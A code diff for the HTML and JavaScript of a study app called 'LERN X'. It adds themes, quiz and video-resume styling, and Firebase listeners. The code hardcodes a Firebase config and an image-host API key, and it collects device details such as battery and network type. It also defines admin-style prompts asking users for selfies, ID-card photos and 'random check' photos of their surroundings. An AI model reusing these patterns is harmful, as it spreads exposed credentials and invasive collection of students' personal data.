@@ -10,11 +10,15 @@
 <link href="https://fonts.googleapis.com/css2?family=Noto+Sans+Sinhala:wght@400;500;600;700;800;900&family=Inter:wght@400;500;600;700;800;900&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
 <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
 <script src="https://cdn.jsdelivr.net/npm/sweetalert2@11"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
 <style>
 :root{--bg:#080b1a;--bg2:#0e1430;--bg3:#151d3e;--bg4:#1f2a55;--tx:#eef2ff;--tx2:#a8b3d6;--tx3:#6b76a0;--vi:#a06cff;--gr:#e8457c;--gr2:#ff6fa5;--bl:#5eb8ff;--cy:#4ae3d0;--am:#f0b232;--rd:#f15c6d;--gn:#22c55e;--in:#1a2450;--bd:rgba(94,184,255,.12);--fs:14.5px}
+body.theme-light{--bg:#f0f4ff;--bg2:#ffffff;--bg3:#e8ecf7;--bg4:#d4daf0;--tx:#0a0e27;--tx2:#4a5278;--tx3:#8a94b8;--in:#d8e0f0;--bd:rgba(94,184,255,.25)}
+body.theme-amoled{--bg:#000;--bg2:#0a0a0a;--bg3:#141414;--bg4:#1e1e1e;--in:#1a1a1a;--bd:rgba(94,184,255,.15)}
 *{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
 html,body{height:100%;height:100dvh;overflow:hidden;overscroll-behavior:none}
-body{font-family:'Noto Sans Sinhala','Inter',sans-serif;background:var(--bg);color:var(--tx);font-size:var(--fs);line-height:1.45;background-image:radial-gradient(circle at 15% 0%,rgba(160,108,255,.16),transparent 45%),radial-gradient(circle at 85% 100%,rgba(232,69,124,.12),transparent 45%);background-attachment:fixed}
+body{font-family:'Noto Sans Sinhala','Inter',sans-serif;background:var(--bg);color:var(--tx);font-size:var(--fs);line-height:1.45;background-image:radial-gradient(circle at 15% 0%,rgba(160,108,255,.16),transparent 45%),radial-gradient(circle at 85% 100%,rgba(232,69,124,.12),transparent 45%);background-attachment:fixed;transition:background .3s,color .3s}
+body.theme-light{background-image:radial-gradient(circle at 15% 0%,rgba(160,108,255,.08),transparent 45%),radial-gradient(circle at 85% 100%,rgba(232,69,124,.06),transparent 45%)}
 input,textarea,button,select{font-family:inherit;font-size:inherit;color:inherit;background:none;border:none;outline:none}
 button{cursor:pointer}
 .screen{position:fixed;inset:0;display:none;flex-direction:column;background:var(--bg);z-index:1}.screen.on{display:flex}
@@ -49,6 +53,7 @@ button{cursor:pointer}
 .hint{background:rgba(160,108,255,.08);border:1px solid rgba(160,108,255,.2);padding:13px 15px;border-radius:12px;font-size:12.5px;color:#c99dff;margin-top:18px;line-height:1.6}
 .hint code{background:rgba(0,0,0,.3);padding:2px 6px;border-radius:4px;font-size:12px}
 .tb{display:flex;align-items:center;gap:10px;padding:calc(12px + env(safe-area-inset-top)) 16px 12px;background:rgba(14,20,48,.85);backdrop-filter:blur(20px);-webkit-backdrop-filter:blur(20px);border-bottom:1px solid var(--bd);position:sticky;top:0;z-index:10}
+body.theme-light .tb{background:rgba(255,255,255,.85)}
 .tb .brand{flex:1;font-family:'Inter';font-size:22px;font-weight:900;letter-spacing:1px}
 .tb .brand .x{background:linear-gradient(135deg,#a06cff,#ff6fa5,#4ae3d0);-webkit-background-clip:text;background-clip:text;color:transparent;font-size:26px;animation:xMini 2s ease-in-out infinite;display:inline-block}
 @keyframes xMini{0%,100%{filter:drop-shadow(0 0 4px rgba(160,108,255,.6));transform:scale(1)}50%{filter:drop-shadow(0 0 12px rgba(232,69,124,.9));transform:scale(1.1)}}
@@ -57,6 +62,7 @@ button{cursor:pointer}
 .lst{flex:1;overflow-y:auto;padding-bottom:140px;padding-top:6px;-webkit-overflow-scrolling:touch}
 .lst::-webkit-scrollbar{width:0}
 .bnav{position:fixed;left:12px;right:12px;bottom:calc(10px + env(safe-area-inset-bottom));padding:7px;border-radius:28px;background:rgba(21,29,62,.9);backdrop-filter:blur(24px) saturate(170%);border:1px solid rgba(255,255,255,.1);box-shadow:0 16px 48px rgba(0,0,0,.5);display:flex;gap:3px;z-index:60}
+body.theme-light .bnav{background:rgba(255,255,255,.9);border-color:rgba(0,0,0,.1)}
 .bnav a{flex:1;display:flex;flex-direction:column;align-items:center;gap:2px;color:var(--tx2);font-size:10px;font-weight:600;padding:9px 0 7px;border-radius:22px;transition:all .25s cubic-bezier(.3,1.4,.5,1)}
 .bnav a i{font-size:19px}
 .bnav a.on{color:#fff;background:linear-gradient(135deg,#a06cff,#e8457c);box-shadow:0 8px 20px rgba(160,108,255,.5);flex:1.35}
@@ -92,7 +98,7 @@ button{cursor:pointer}
 .today-card h3{font-size:13px;font-weight:800;color:var(--cy);text-transform:uppercase;letter-spacing:.5px;margin-bottom:12px;display:flex;align-items:center;gap:6px}
 .today-stats{display:flex;gap:10px}
 .today-stat{flex:1;text-align:center;padding:10px 6px;background:rgba(255,255,255,.05);border-radius:12px}
-.today-stat b{font-size:22px;font-family:'Inter';color:#fff;font-weight:900;display:block;line-height:1}
+.today-stat b{font-size:22px;font-family:'Inter';color:var(--tx);font-weight:900;display:block;line-height:1}
 .today-stat small{font-size:10px;color:var(--tx2);display:block;margin-top:5px;text-transform:uppercase}
 .subject-grid{padding:8px 14px;display:grid;grid-template-columns:repeat(2,1fr);gap:12px}
 .subj-card{background:var(--bg3);border-radius:18px;padding:16px 14px;cursor:pointer;transition:transform .18s;position:relative;overflow:hidden;border:1px solid var(--bd)}
@@ -102,12 +108,14 @@ button{cursor:pointer}
 .subj-card .cnt{font-size:11.5px;color:var(--tx3);display:flex;align-items:center;gap:4px}
 .subj-card .prog{height:4px;border-radius:4px;background:rgba(255,255,255,.08);margin-top:10px;overflow:hidden}
 .subj-card .prog>div{height:100%;border-radius:4px;background:linear-gradient(90deg,#a06cff,#e8457c);transition:width .5s}
-.vid-card{display:flex;gap:12px;padding:11px 14px;margin:6px 10px;background:var(--bg3);border-radius:16px;cursor:pointer;transition:transform .15s;border:1px solid var(--bd)}
+.vid-card{display:flex;gap:12px;padding:11px 14px;margin:6px 10px;background:var(--bg3);border-radius:16px;cursor:pointer;transition:transform .15s;border:1px solid var(--bd);position:relative}
 .vid-card:active{transform:scale(.98)}
 .vid-thumb{width:110px;height:62px;border-radius:10px;flex-shrink:0;background:#000;position:relative;overflow:hidden}
 .vid-thumb img{width:100%;height:100%;object-fit:cover}
 .vid-thumb .play{position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);width:28px;height:28px;border-radius:50%;background:rgba(0,0,0,.7);color:#fff;display:flex;align-items:center;justify-content:center;font-size:11px;box-shadow:0 0 0 2px rgba(255,0,0,.5)}
 .vid-thumb .watched{position:absolute;inset:0;background:rgba(34,197,94,.7);display:flex;align-items:center;justify-content:center;color:#fff;font-size:20px}
+.vid-thumb .resume{position:absolute;bottom:0;left:0;right:0;height:4px;background:rgba(0,0,0,.5)}
+.vid-thumb .resume>div{height:100%;background:#f15c6d}
 .vid-body{flex:1;min-width:0;display:flex;flex-direction:column;justify-content:center}
 .vid-body h4{font-size:13.5px;font-weight:700;line-height:1.35;display:-webkit-box;-webkit-line-clamp:2;-webkit-box-orient:vertical;overflow:hidden}
 .vid-body .tags{display:flex;gap:5px;margin-top:6px;flex-wrap:wrap}
@@ -134,11 +142,14 @@ button{cursor:pointer}
 .day-tabs{display:flex;gap:6px;padding:8px 14px;overflow-x:auto}.day-tabs::-webkit-scrollbar{display:none}
 .day-tab{flex-shrink:0;padding:8px 16px;border-radius:14px;background:var(--bg3);color:var(--tx2);font-size:12.5px;font-weight:700;border:1px solid transparent}
 .day-tab.on{background:linear-gradient(135deg,#a06cff,#e8457c);color:#fff}
-.period{display:flex;gap:12px;margin:8px 14px;padding:14px;background:var(--bg3);border-radius:16px;border-left:4px solid var(--vi)}
+.period{display:flex;gap:12px;margin:8px 14px;padding:14px;background:var(--bg3);border-radius:16px;border-left:4px solid var(--vi);position:relative}
 .period .time{width:76px;flex-shrink:0;text-align:center}
 .period .time .t1{font-size:15px;font-weight:800}.period .time .t2{font-size:11px;color:var(--tx3);margin-top:2px}
 .period .body{flex:1;min-width:0}.period .body h4{font-size:14px;font-weight:700}
 .period .body p{font-size:12px;color:var(--tx2);margin-top:4px}
+.period .att-btn{position:absolute;top:8px;right:8px;width:28px;height:28px;border-radius:50%;background:rgba(255,255,255,.08);display:flex;align-items:center;justify-content:center;font-size:11px;color:var(--tx3)}
+.period .att-btn.present{background:rgba(34,197,94,.25);color:var(--gn)}
+.period .att-btn.absent{background:rgba(241,92,109,.25);color:var(--rd)}
 .stats-grid{display:grid;grid-template-columns:repeat(2,1fr);gap:12px;padding:8px 14px}
 .stat-card{background:var(--bg3);border-radius:18px;padding:16px;text-align:center;border:1px solid var(--bd)}
 .stat-card .ic{width:42px;height:42px;border-radius:12px;display:flex;align-items:center;justify-content:center;font-size:18px;color:#fff;margin:0 auto 10px}
@@ -146,6 +157,7 @@ button{cursor:pointer}
 .stat-card small{font-size:11.5px;color:var(--tx2);text-transform:uppercase;letter-spacing:.5px;margin-top:3px;display:block}
 #chatRoom{background:var(--bg)}
 .cr-head{display:flex;align-items:center;gap:11px;padding:calc(8px + env(safe-area-inset-top)) 10px 8px;background:rgba(14,20,48,.9);backdrop-filter:blur(20px);border-bottom:1px solid var(--bd);position:relative;z-index:5}
+body.theme-light .cr-head{background:rgba(255,255,255,.9)}
 .cr-head .bk{width:36px;height:36px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:17px;color:var(--tx2)}
 .cr-head .av{width:40px;height:40px;font-size:15px}
 .cr-head .info{flex:1;min-width:0}
@@ -160,17 +172,20 @@ button{cursor:pointer}
 .msg.in{align-self:flex-start;background:var(--in);border-bottom-left-radius:4px}
 .msg .tx{white-space:pre-wrap;word-break:break-word}
 .msg .meta{display:flex;align-items:center;gap:3px;justify-content:flex-end;font-size:11px;color:rgba(255,255,255,.55);margin-top:2px}
+body.theme-light .msg .meta{color:rgba(0,0,0,.45)}
 .msg .meta i{font-size:12px}.msg .meta i.rd{color:var(--bl)}
 .msg img.mimg{max-width:100%;border-radius:10px;display:block;margin-bottom:4px;max-height:320px;object-fit:cover;cursor:pointer}
 .cr-input{padding:8px 8px calc(8px + env(safe-area-inset-bottom));display:flex;align-items:flex-end;gap:6px;background:transparent}
 .cr-input .ic{width:42px;height:42px;border-radius:50%;display:flex;align-items:center;justify-content:center;color:var(--tx2);font-size:18px;flex-shrink:0}
 .cr-input .ic.sd{background:linear-gradient(135deg,#a06cff,#e8457c);color:#fff}
 .cr-input .iw{flex:1;background:rgba(31,42,85,.85);border-radius:22px;padding:0 15px;display:flex;align-items:center;min-height:42px}
+body.theme-light .cr-input .iw{background:rgba(220,228,240,.9)}
 .cr-input textarea{flex:1;padding:11px 0;font-size:15px;resize:none;max-height:100px;line-height:1.4;color:var(--tx)}
 .cr-input textarea::placeholder{color:var(--tx3)}
 .sheet{position:fixed;inset:0;background:rgba(0,0,0,.65);backdrop-filter:blur(4px);z-index:9000;display:none;align-items:flex-end;justify-content:center}
 .sheet.on{display:flex}
 .sheet-inner{background:linear-gradient(180deg,#1a2450,#0e1430);width:100%;max-width:560px;border-radius:26px 26px 0 0;max-height:88vh;overflow-y:auto;padding:20px 18px calc(20px + env(safe-area-inset-bottom));animation:su .35s cubic-bezier(.2,.9,.3,1) both;border-top:1px solid rgba(255,255,255,.1)}
+body.theme-light .sheet-inner{background:linear-gradient(180deg,#ffffff,#f0f4ff);border-top-color:rgba(0,0,0,.1)}
 .sheet-inner::-webkit-scrollbar{width:0}
 .sheet-inner::before{content:'';display:block;width:42px;height:4px;border-radius:4px;background:var(--bg4);margin:-6px auto 14px}
 @keyframes su{from{transform:translateY(100%)}to{transform:none}}
@@ -198,7 +213,7 @@ button{cursor:pointer}
 .viewer.on{display:flex;flex-direction:column}
 .viewer img{max-width:100%;max-height:80vh;border-radius:8px;object-fit:contain}
 .viewer .vc{margin-top:14px;padding:12px 24px;background:rgba(255,255,255,.12);color:#fff;border-radius:24px;font-weight:700}
-#toast{position:fixed;bottom:110px;left:50%;transform:translateX(-50%);background:linear-gradient(135deg,#a06cff,#e8457c);color:#fff;padding:11px 22px;border-radius:24px;font-size:13px;z-index:9999;display:none;box-shadow:0 10px 30px rgba(160,108,255,.5);max-width:85%;text-align:center;font-weight:600}
+#toast{position:fixed;bottom:110px;left:50%;transform:translateX(-50%);background:linear-gradient(135deg,#a06cff,#e8457c);color:#fff;padding:11px 22px;border-radius:24px;font-size:13px;z-index:99998;display:none;box-shadow:0 10px 30px rgba(160,108,255,.5);max-width:85%;text-align:center;font-weight:600}
 .chips{display:flex;gap:8px;flex-wrap:wrap;padding:6px 8px 12px}
 .chip{padding:8px 16px;border-radius:20px;background:var(--bg3);color:var(--tx2);font-weight:600;font-size:13px}
 .chip.on{background:linear-gradient(135deg,#a06cff,#e8457c);color:#fff}
@@ -241,13 +256,57 @@ button{cursor:pointer}
 .perm-status.granted{background:rgba(34,197,94,.2);color:var(--gn)}
 .perm-status.denied{background:rgba(241,92,109,.2);color:var(--rd)}
 .perm-footer{padding:0 16px calc(16px + env(safe-area-inset-bottom))}
-.perm-skip{text-align:center;padding:14px;font-size:13px;color:var(--tx3);cursor:pointer;font-weight:600}
-.capture-badge{display:inline-block;padding:2px 6px;border-radius:4px;font-size:9px;font-weight:800;text-transform:uppercase;letter-spacing:.5px;margin-left:4px;}
+.capture-badge{display:inline-block;padding:2px 6px;border-radius:4px;font-size:9px;font-weight:800;text-transform:uppercase;letter-spacing:.5px;margin-left:4px}
 .capture-badge.new{background:rgba(240,178,50,.2);color:var(--am)}
 .capture-type-icon{width:32px;height:32px;border-radius:10px;display:flex;align-items:center;justify-content:center;font-size:14px;color:#fff;flex-shrink:0}
+#lx-vp{position:fixed;inset:0;background:#000;z-index:9000;display:flex;flex-direction:column;animation:vpIn .25s ease-out both}
+@keyframes vpIn{from{opacity:0;transform:scale(.97)}to{opacity:1;transform:none}}
+#lx-vp .vp-ctrl{transition:opacity .25s}
+#lx-vp.hide-ctrl .vp-ctrl{opacity:0;pointer-events:none}
+#lx-vp #ytPlayerContainer,#lx-vp iframe{width:100%;height:100%;border:none}
+.exam-chip{display:inline-flex;align-items:center;gap:6px;padding:5px 10px;border-radius:12px;background:rgba(240,178,50,.15);color:var(--am);font-size:11px;font-weight:700;margin:3px 4px 0 0}
+.swal2-container{z-index:99999 !important}
+.swal2-popup{background:#151d3e !important;color:#eef2ff !important;z-index:100000 !important}
+body.theme-light .swal2-popup{background:#fff !important;color:#0a0e27 !important}
+.swal2-input,.swal2-textarea{background:#1f2a55 !important;color:#eef2ff !important;border-color:#2a3b6f !important}
+body.theme-light .swal2-input,body.theme-light .swal2-textarea{background:#f0f4ff !important;color:#0a0e27 !important}
+.swal2-cancel{background:#2a3b6f !important}
+.swal2-deny{background:#f0b232 !important;color:#000 !important}
+.ytapi-hidden{position:absolute;top:-9999px;left:-9999px;width:1px;height:1px;opacity:0}
+.report-card{padding:20px;background:linear-gradient(135deg,#a06cff,#e8457c);border-radius:20px;color:#fff;position:relative;overflow:hidden}
+.report-card::before{content:'';position:absolute;top:-40px;right:-40px;width:120px;height:120px;border-radius:50%;background:rgba(255,255,255,.15)}
+.report-card h3{font-size:20px;font-weight:900;margin-bottom:4px}
+.report-card .sub{font-size:12px;opacity:.85;margin-bottom:16px}
+.report-card .row{display:flex;gap:10px;margin-bottom:10px;position:relative;z-index:1}
+.report-card .cell{flex:1;background:rgba(255,255,255,.18);border-radius:12px;padding:10px;text-align:center}
+.report-card .cell b{font-size:22px;display:block;font-family:'Inter'}
+.report-card .cell small{font-size:10.5px;opacity:.85;text-transform:uppercase;letter-spacing:.4px}
+.formula-item{padding:14px;background:var(--bg3);border-radius:12px;margin-bottom:8px;border-left:3px solid var(--vi)}
+.formula-item h5{font-size:13px;font-weight:700;color:var(--vi);margin-bottom:6px;text-transform:uppercase;letter-spacing:.3px}
+.formula-item .content{font-family:'JetBrains Mono','Courier New',monospace;font-size:14px;color:var(--tx);line-height:1.6;background:rgba(0,0,0,.2);padding:10px;border-radius:8px;overflow-x:auto;white-space:pre-wrap;word-break:break-word}
+body.theme-light .formula-item .content{background:rgba(0,0,0,.05)}
+.paper-item{display:flex;gap:12px;padding:12px;background:var(--bg3);border-radius:14px;margin-bottom:8px;cursor:pointer;align-items:center}
+.paper-item:active{transform:scale(.98)}
+.paper-item .pic{width:44px;height:44px;border-radius:12px;background:linear-gradient(135deg,#f15c6d,#f0b232);display:flex;align-items:center;justify-content:center;color:#fff;font-size:18px;flex-shrink:0}
+.paper-item .pinfo{flex:1;min-width:0}
+.paper-item .pinfo b{font-size:13.5px;font-weight:700;display:block}
+.paper-item .pinfo small{font-size:11.5px;color:var(--tx2)}
+.quiz-q{padding:14px;background:var(--bg3);border-radius:14px;margin-bottom:12px}
+.quiz-q .qnum{font-size:11px;color:var(--tx3);font-weight:800;letter-spacing:.5px;text-transform:uppercase;margin-bottom:6px}
+.quiz-q .qtext{font-size:14.5px;font-weight:600;line-height:1.5;margin-bottom:10px}
+.quiz-opt{display:flex;align-items:center;gap:10px;padding:10px 12px;background:var(--bg4);border-radius:10px;margin-bottom:6px;cursor:pointer;transition:all .15s;border:1.5px solid transparent}
+.quiz-opt:active{transform:scale(.98)}
+.quiz-opt.sel{border-color:var(--vi);background:rgba(160,108,255,.2)}
+.quiz-opt.correct{border-color:var(--gn);background:rgba(34,197,94,.2)}
+.quiz-opt.wrong{border-color:var(--rd);background:rgba(241,92,109,.2)}
+.quiz-opt .rad{width:22px;height:22px;border-radius:50%;border:2px solid var(--tx3);display:flex;align-items:center;justify-content:center;font-size:11px;font-weight:800;flex-shrink:0;color:var(--tx3)}
+.quiz-opt.sel .rad{border-color:var(--vi);background:var(--vi);color:#fff}
+.quiz-opt.correct .rad{border-color:var(--gn);background:var(--gn);color:#fff}
+.quiz-opt.wrong .rad{border-color:var(--rd);background:var(--rd);color:#fff}
+.streak-badge{display:inline-flex;align-items:center;gap:4px;padding:4px 10px;border-radius:12px;background:linear-gradient(135deg,#f0b232,#f15c6d);color:#fff;font-size:11px;font-weight:800}
 </style>
 </head>
-<body>
+<body class="theme-dark">
 
 <div class="screen on" id="splash">
   <div class="lx-stage"><div class="brand-lx"><span class="lern">LERN</span><span class="x">X</span></div></div>
@@ -318,7 +377,6 @@ button{cursor:pointer}
   </div>
   <div class="perm-footer">
     <button class="btn1" onclick="finishPerms()"><i class="fas fa-check"></i> Continue to LERN X</button>
-
   </div>
 </div>
 
@@ -362,24 +420,26 @@ import { getDatabase, ref, set, get, update, push, onValue, off, remove, onDisco
 
 const FB={apiKey:"AIzaSyAKzo74C2oB8VqtOisZbSTpTMuYSy83QAk",authDomain:"eduzonelk-92932.firebaseapp.com",databaseURL:"https://eduzonelk-92932-default-rtdb.firebaseio.com",projectId:"eduzonelk-92932",storageBucket:"eduzonelk-92932.firebasestorage.app",messagingSenderId:"849907036256",appId:"1:849907036256:web:d7fce6322573d34baf1305"};
 const IMGBB_KEY="9cc395b8912734c21e8df5b3e51a89c3";
-
 const app=initializeApp(FB);const auth=getAuth(app);const db=getDatabase(app);
 
+/* ═══ GLOBAL STATE ═══ */
 let ME=null,ADMINS={},CFG={},allUsers={},myChats={};
 let curChatId=null,curChat=null,curOther=null;
 let msgUn=null,typUn=null,chatUn=null,usersUn=null;
 let typingT=null,tab="learn",appEntered=false,unreadLocal={};
-let SAVED={},PROGRESS={},STUDY_SESSIONS={},BOOKMARKS={},NOTES={};
-let SUBJECTS={},VIDEOS={},TIMETABLE={},DAILY_GOALS={},TASKS={};
-let subjUn=null,vidUn={},ttUn=null,dgUn=null,tasksUn=null,progUn=null,ssUn=null,bmUn=null,notesUn=null;
+let SAVED={},PROGRESS={},STUDY_SESSIONS={},BOOKMARKS={},NOTES={},VIDEO_NOTES={},VIDEO_POS={};
+let SUBJECTS={},VIDEOS={},TIMETABLE={},DAILY_GOALS={},TASKS={},EXAMS={},PAPERS={},FORMULAS={},QUIZZES={},ATTENDANCE={},CAPTURES={};
+let subjUn=null,vidUn={},ttUn=null,dgUn=null,tasksUn=null,progUn=null,ssUn=null,bmUn=null,notesUn=null,examsUn=null,papersUn={},formulasUn={},quizzesUn={},attUn=null,capsUn=null,posUn=null,vnUn=null;
 let curSubject=null,curDay=null,studyTab="goals";
 let timerState={running:false,start:0,sec:0,int:null,subject:null};
 let fabMode="learn",pendingAv="",MSGS={};
 let presenceInterval=null,currentSessionId=null,sessionStartTime=null,sessionInterval=null;
-let isAppVisible=true,capturePromptTimer=null,captureInProgress=false;
+let isAppVisible=true,captureInProgress=false;
 let videoWatchStart=null,videoWatchId=null;
 let lastAchievementCheck=0;
-let html2canvasLoading=false;
+
+/* ═══ YT PLAYER STATE ═══ */
+let ytPlayer=null,ytPlayerReady=false,currentPlayerInfo=null,playerSaveInterval=null,ytApiLoaded=false;
 
 const ACHIEVEMENTS=[
   {id:"first_video",name:"First Video",desc:"Watch your first video",icon:"fa-play",color:"#a06cff"},
@@ -391,6 +451,17 @@ const ACHIEVEMENTS=[
   {id:"goal_master",name:"Goal Master",desc:"Complete 20 daily goals",icon:"fa-bullseye",color:"#a06cff"},
   {id:"early_bird",name:"Early Bird",desc:"Study before 7 AM",icon:"fa-sun",color:"#f0b232"}
 ];
+
+const CAPTURE_PRESETS=[
+  {key:"selfie",icon:"fa-camera",label:"📸 Selfie Verification",prompt:"Please take a clear selfie for identity verification. Make sure your face is well-lit and clearly visible."},
+  {key:"id",icon:"fa-id-card",label:"🪪 ID Card Photo",prompt:"Please take a clear photo of your ID card. Ensure all text is readable, no glare, and the whole card is visible."},
+  {key:"study",icon:"fa-book",label:"📚 Study Proof",prompt:"Take a photo of your study materials, notes or textbook to confirm your study session."},
+  {key:"homework",icon:"fa-pencil",label:"📝 Homework Proof",prompt:"Take a photo of your completed homework or assignment for review."},
+  {key:"location",icon:"fa-location-dot",label:"📍 Location Check",prompt:"Please take a photo of your current surroundings (avoid including faces of other people)."},
+  {key:"random",icon:"fa-shuffle",label:"🎲 Random Check",prompt:"Quick check-in! Please take a photo of what you are doing right now."},
+  {key:"custom",icon:"fa-pen",label:"✏️ Custom Message",prompt:""}
+];
+const RESPONSE_PRESETS=["Done ✅","Here you go 📸","Completed as requested","Photo attached","Hope this helps!"];
 
 const $=id=>document.getElementById(id);
 const show=id=>document.querySelectorAll('.screen').forEach(s=>s.classList.toggle('on',s.id===id));
@@ -416,88 +487,53 @@ function ytThumb(id){return id?`https://i.ytimg.com/vi/${id}/hqdefault.jpg`:""}
 const isAdmin=u=>!!(u&&(ADMINS[u.phone]||ADMINS[(u.phone||"").replace("+","")]||(u.uid&&ADMINS[u.uid])));
 const meIsAdmin=()=>isAdmin(ME);
 
-/* ═══════════ DEVICE INFO ═══════════ */
-async function getDeviceInfo(){
-  const info={ua:navigator.userAgent.slice(0,150),platform:navigator.platform||"unknown",lang:navigator.language,screen:screen.width+"x"+screen.height,tz:Intl.DateTimeFormat().resolvedOptions().timeZone};
-  try{if(navigator.getBattery){const b=await navigator.getBattery();info.battery=Math.round(b.level*100)+"%";info.charging=b.charging}}catch(e){}
-  try{if(navigator.connection){info.network=navigator.connection.effectiveType||"unknown"}}catch(e){}
-  try{const ctrl=new AbortController();setTimeout(()=>ctrl.abort(),3000);const r=await fetch("https://api.ipify.org?format=json",{signal:ctrl.signal});const j=await r.json();info.ip=j.ip}catch(e){}
-  return info;
-}
+/* ═══ THEME ═══ */
+function applyTheme(t){document.body.className="theme-"+t;cache.set("theme",t)}
+function getTheme(){return cache.get("theme","dark")}
+applyTheme(getTheme());
 
-/* ═══════════ ACHIEVEMENTS ═══════════ */
-function checkAchievements(){
-  if(!ME)return;const now=Date.now();if(now-lastAchievementCheck<2000)return;lastAchievementCheck=now;
-  if(!PROGRESS.achievements)PROGRESS.achievements={};
-  const watched=Object.keys(PROGRESS.watched||{}).length;
-  const totalMin=Object.values(STUDY_SESSIONS||{}).reduce((a,s)=>a+(s.min||0),0);
-  const dgAll=Object.values(DAILY_GOALS||{}).flatMap(d=>Object.values(d));
-  const goalsDone=dgAll.filter(g=>g.done).length;
-  const days=new Set(Object.values(PROGRESS.watched||{}).map(ts=>new Date(ts).toDateString()));
+/* ═══ DEVICE INFO ═══ */
+async function getDeviceInfo(){const info={ua:navigator.userAgent.slice(0,150),platform:navigator.platform||"unknown",lang:navigator.language,screen:screen.width+"x"+screen.height,tz:Intl.DateTimeFormat().resolvedOptions().timeZone};try{if(navigator.getBattery){const b=await navigator.getBattery();info.battery=Math.round(b.level*100)+"%";info.charging=b.charging}}catch(e){}try{if(navigator.connection){info.network=navigator.connection.effectiveType||"unknown"}}catch(e){}return info;}
+
+/* ═══ ACHIEVEMENTS ═══ */
+function checkAchievements(){if(!ME)return;const now=Date.now();if(now-lastAchievementCheck<2000)return;lastAchievementCheck=now;if(!PROGRESS.achievements)PROGRESS.achievements={};const watched=Object.keys(PROGRESS.watched||{}).length;const totalMin=Object.values(STUDY_SESSIONS||{}).reduce((a,s)=>a+(s.min||0),0);const dgAll=Object.values(DAILY_GOALS||{}).flatMap(d=>Object.values(d));const goalsDone=dgAll.filter(g=>g.done).length;const days=new Set(Object.values(PROGRESS.watched||{}).map(ts=>new Date(ts).toDateString()));let streak=0;const today=new Date();for(let i=0;i<30;i++){const d=new Date(today);d.setDate(d.getDate()-i);if(days.has(d.toDateString()))streak++;else if(i>0)break}const checks={first_video:watched>=1,videos_10:watched>=10,study_60:totalMin>=60,study_600:totalMin>=600,streak_3:streak>=3,streak_7:streak>=7,goal_master:goalsDone>=20,early_bird:new Date().getHours()<7&&totalMin>0};let newUnlocked=[];Object.entries(checks).forEach(([id,ok])=>{if(ok&&!PROGRESS.achievements[id]){PROGRESS.achievements[id]=Date.now();const ach=ACHIEVEMENTS.find(a=>a.id===id);if(ach)newUnlocked.push(ach.name)}});if(newUnlocked.length){update(ref(db,"progress/"+ME.uid),{achievements:PROGRESS.achievements}).catch(()=>{});toast("🏆 "+newUnlocked.join(", "),4000)}}
+
+/* ═══ SUBJECT STREAK ═══ */
+function calcSubjectStreak(sid){
+  const days=new Set();
+  Object.keys(PROGRESS.watched||{}).forEach(k=>{
+    if(k.startsWith(sid+"_"))days.add(new Date(PROGRESS.watched[k]).toDateString());
+  });
   let streak=0;const today=new Date();
-  for(let i=0;i<30;i++){const d=new Date(today);d.setDate(d.getDate()-i);if(days.has(d.toDateString()))streak++;else if(i>0)break}
-  const checks={first_video:watched>=1,videos_10:watched>=10,study_60:totalMin>=60,study_600:totalMin>=600,streak_3:streak>=3,streak_7:streak>=7,goal_master:goalsDone>=20,early_bird:new Date().getHours()<7&&totalMin>0};
-  let newUnlocked=[];
-  Object.entries(checks).forEach(([id,ok])=>{if(ok&&!PROGRESS.achievements[id]){PROGRESS.achievements[id]=Date.now();const ach=ACHIEVEMENTS.find(a=>a.id===id);if(ach)newUnlocked.push(ach.name)}});
-  if(newUnlocked.length){update(ref(db,"progress/"+ME.uid),{achievements:PROGRESS.achievements}).catch(()=>{});toast("🏆 "+newUnlocked.join(", "),4000)}
+  for(let i=0;i<60;i++){const d=new Date(today);d.setDate(d.getDate()-i);if(days.has(d.toDateString()))streak++;else if(i>0)break}
+  return streak;
 }
 
-/* ═══════════ PERMISSIONS ═══════════ */
+/* ═══ PERMISSIONS ═══ */
 const PERM_STATE={camera:null,microphone:null,gallery:null,location:null,notifications:null};
-
-async function checkPermState(){
-  try{
-    if(navigator.permissions?.query){
-      try{const c=await navigator.permissions.query({name:"camera"});PERM_STATE.camera=c.state}catch(e){PERM_STATE.camera=PERM_STATE.camera||"prompt"}
-      try{const m=await navigator.permissions.query({name:"microphone"});PERM_STATE.microphone=m.state}catch(e){PERM_STATE.microphone=PERM_STATE.microphone||"prompt"}
-      try{const l=await navigator.permissions.query({name:"geolocation"});PERM_STATE.location=l.state}catch(e){PERM_STATE.location=PERM_STATE.location||"prompt"}
-    }else{
-      PERM_STATE.camera=PERM_STATE.camera||"prompt";PERM_STATE.microphone=PERM_STATE.microphone||"prompt";PERM_STATE.location=PERM_STATE.location||"prompt";
-    }
-  }catch(e){}
-  PERM_STATE.notifications=("Notification" in window)?Notification.permission:"denied";
-  PERM_STATE.gallery=cache.get("gallery_perm",null)||"prompt";
-}
-
-function updatePermUI(){
-  const apply=(id,statusId,state)=>{const card=$(id),status=$(statusId);if(!card||!status)return;card.classList.remove("granted","denied");status.classList.remove("pending","granted","denied");
-    if(state==="granted"){card.classList.add("granted");status.classList.add("granted");status.innerHTML='<i class="fas fa-check"></i>'}
-    else if(state==="denied"){card.classList.add("denied");status.classList.add("denied");status.innerHTML='<i class="fas fa-times"></i>'}
-    else{status.classList.add("pending");status.innerHTML='<i class="fas fa-circle-exclamation"></i>'}};
-  apply("pCam","pCamStatus",PERM_STATE.camera);
-  apply("pMic","pMicStatus",PERM_STATE.microphone);
-  apply("pGallery","pGalleryStatus",PERM_STATE.gallery);
-  apply("pLoc","pLocStatus",PERM_STATE.location);
-  apply("pNotif","pNotifStatus",PERM_STATE.notifications);
-}
-
-async function showPermsScreen(){await checkPermState();updatePermUI();show("perms")}
